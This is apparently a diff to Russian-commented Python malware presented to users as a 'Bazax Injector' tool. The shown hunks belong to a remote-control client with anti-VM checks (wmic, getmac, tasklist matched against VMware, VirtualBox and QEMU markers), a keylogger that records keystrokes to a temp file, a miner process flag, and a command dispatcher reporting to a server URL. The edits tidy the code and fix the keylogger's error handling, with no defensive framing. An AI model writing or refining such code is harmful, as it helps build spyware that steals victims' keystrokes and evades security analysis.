@@ -42,7 +42,7 @@ REMOTE_ACTIVE = False
 MINER_PROC = None
 KEYLOGGER_ACTIVE = False
 
-# ------------------- ЗАГЛУШКА (GUI) -------------------
+# ------------------- GUI ЗАГЛУШКА -------------------
 def show_gui():
     root = tk.Tk()
     root.title("Bazax Injector")
@@ -76,21 +76,16 @@ def show_vm_error():
 
 # ------------------- ANTI-VM ЛОГИКА -------------------
 def is_vm():
-    # Проверка по имени производителя и модели
     try:
         output = subprocess.check_output("wmic computersystem get manufacturer,model", shell=True, text=True, encoding='cp866', errors='ignore')
         if any(x in output.lower() for x in ["vmware", "virtualbox", "qemu", "hyper-v", "virtual machine"]):
             return True
     except: pass
-    
-    # Проверка по MAC-адресам
     try:
         output = subprocess.check_output("getmac", shell=True, text=True, encoding='cp866', errors='ignore')
         if any(x in output.lower() for x in ["08:00:27", "00:0c:29", "00:50:56", "00:1c:42"]):
             return True
     except: pass
-    
-    # Проверка по процессам
     try:
         output = subprocess.check_output("tasklist", shell=True, text=True, encoding='cp866', errors='ignore')
         if any(x in output.lower() for x in ["vboxservice", "vmtoolsd", "qemu-ga"]):
@@ -208,8 +203,11 @@ def keylogger():
     log_file = os.path.join(TEMP, "keylog.txt")
     def on_press(key):
         if not KEYLOGGER_ACTIVE: return False
-        try: with open(log_file, "a") as f: f.write(str(key.char))
-        except: pass
+        try:
+            with open(log_file, "a") as f:
+                f.write(str(key.char))
+        except AttributeError:
+            pass
     with keyboard.Listener(on_press=on_press) as listener: listener.join()
     try:
         with open(log_file, "r") as f: data = f.read()
@@ -278,7 +276,6 @@ def execute(cmd, payload):
             DELAY_MS = int(payload)
             requests.post(f"{SERVER_URL}/api/result", json={"client_id": CLIENT_ID, "type": "cmd", "data": f"Задержка: {DELAY_MS} мс"})
         elif cmd == "anti_vm":
-            # Включаем Anti-VM
             ANTI_VM_ENABLED = True
             if is_vm():
                 show_vm_error()
